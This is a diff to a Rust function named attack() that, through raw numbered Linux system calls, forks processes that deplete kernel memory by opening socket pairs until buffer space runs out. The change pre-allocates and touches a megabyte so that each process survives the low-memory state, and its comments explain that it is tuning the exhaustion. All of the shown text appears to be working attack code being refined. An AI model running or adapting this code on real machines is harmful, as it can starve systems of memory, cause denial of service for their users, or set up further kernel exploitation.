@@ -1172,8 +1172,10 @@ fn attack() {
     for _ in 0..16 {
         let p = call!(57);
         if p == 0 {
+            // All it needs is made before its turn: once memory is short nobody gets a new page table, and a program that needs one is closed without a word.
+            let (m, mut short, more) = (vec![7u8; 60_000], 0u8, call!(9, 0, 1 << 20, 3, 0x22, -1i64, 0));
+            for o in [0, (1 << 20) - 4096] { unsafe { *((more + o) as *mut u8) = 1; } }
             if call!(0, turn.0, [0u8].as_mut_ptr(), 1) != 1 { call!(60, 0); }
-            let (m, mut short) = (vec![7u8; 60_000], 0u8);
             for _ in 0..480 {
                 let mut p = [0i32; 2];
                 if call!(53, 1, 0x801, 0, p.as_mut_ptr()) < 0 { short = if std::io::Error::last_os_error().raw_os_error() == Some(105) { 1 } else { 2 }; break; }
@@ -1181,10 +1183,7 @@ fn attack() {
                 if short == 1 { break; }
             }
             // One more megabyte, so that it's never chance whether a single byte still has room.
-            if short == 1 {
-                let more = call!(9, 0, 1 << 20, 3, 0x22, -1i64, 0);
-                for o in (0..1 << 20).step_by(4096) { unsafe { *((more + o) as *mut u8) = 1; } }
-            }
+            if short == 1 { for o in (0..1 << 20).step_by(4096) { unsafe { *((more + o) as *mut u8) = 1; } } }
             // Shutting the way says that memory is short, because that takes none. A byte can be refused, and the parent would wait for ever.
             if short == 1 || call!(1, go.1, [short].as_ptr(), 1) != 1 { call!(48, go.1, 1); }
             call!(0, wait.0, [0u8].as_mut_ptr(), 1);
